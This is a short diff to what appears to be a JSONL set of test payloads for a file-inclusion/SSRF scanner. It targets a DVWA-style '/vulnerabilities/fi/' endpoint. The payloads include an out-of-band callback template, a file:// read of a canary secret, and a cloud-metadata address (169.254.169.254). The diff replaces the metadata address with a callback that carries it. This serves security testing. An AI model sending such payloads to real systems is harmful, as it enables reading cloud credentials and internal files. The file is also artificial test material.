@@ -1,3 +1,3 @@
 {"path": "/vulnerabilities/fi/", "method": "GET", "location": "query", "param": "page", "raw": "{oast_base}/oast/{nonce}", "decoded": "{oast_base}/oast/{nonce}", "family": "internal_http"}
 {"path": "/vulnerabilities/fi/", "method": "GET", "location": "query", "param": "page", "raw": "file:///gt-canary/secret.txt", "decoded": "file:///gt-canary/secret.txt", "family": "file_scheme"}
-{"path": "/vulnerabilities/fi/", "method": "GET", "location": "query", "param": "page", "raw": "http://169.254.169.254/latest/meta-data/", "decoded": "http://169.254.169.254/latest/meta-data/", "family": "cloud_metadata"}
+{"path": "/vulnerabilities/fi/", "method": "GET", "location": "query", "param": "page", "raw": "{oast_base}/oast/{nonce}?target=169.254.169.254", "decoded": "{oast_base}/oast/{nonce}?target=169.254.169.254", "family": "cloud_metadata"}
